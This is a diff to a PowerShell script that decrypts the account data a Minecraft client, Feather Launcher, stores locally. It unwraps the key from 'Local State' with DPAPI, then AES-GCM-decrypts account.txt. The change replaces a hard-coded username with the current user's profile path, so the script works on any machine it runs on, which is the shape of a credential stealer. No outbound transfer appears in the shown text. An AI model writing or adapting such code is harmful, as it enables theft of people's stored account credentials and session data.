@@ -1,4 +1,3 @@
-
 Add-Type -AssemblyName System.Security
 Add-Type -AssemblyName System.Core
 
@@ -148,18 +147,24 @@ function Decrypt-AESGCM {
     }
 }
 
-# Main execution
+# Main execution - NOW WITH DYNAMIC PATHS
 try {
-    $localStatePath = "C:\Users\backtrack\AppData\Roaming\Feather Launcher\Local State"
-    $accountPath = "C:\Users\backtrack\AppData\Roaming\.feather\account.txt"
+    # Get current user's profile path dynamically
+    $userProfile = $env:USERPROFILE
+    
+    # Build paths using the actual username
+    $localStatePath = Join-Path $userProfile "AppData\Roaming\Feather Launcher\Local State"
+    $accountPath = Join-Path $userProfile "AppData\Roaming\.feather\account.txt"
     
     Write-Host "found feather"
+    Write-Host "Looking for files in: $userProfile"
     
     # Read Local State file
     $content = Read-TextFile $localStatePath
     $base64Key = Extract-Base64Key $content
     
     if ([string]::IsNullOrEmpty($base64Key)) {
+        Write-Host "No encrypted key found"
         exit 1
     }
     
@@ -169,6 +174,7 @@ try {
     # Decrypt with DPAPI
     $aesKey = Decrypt-DPAPI $encryptedBlob
     if ($aesKey -eq $null) {
+        Write-Host "DPAPI decryption failed"
         exit 1
     }
     
@@ -180,6 +186,7 @@ try {
     # Decrypt with AES-GCM
     $decryptedData = Decrypt-AESGCM $aesKey $encryptedAccount
     if ($decryptedData -eq $null) {
+        Write-Host "AES decryption failed"
         exit 1
     }
     
@@ -191,5 +198,6 @@ try {
     exit 0
 }
 catch {
+    Write-Host "Error: $_"
     exit 1
 }
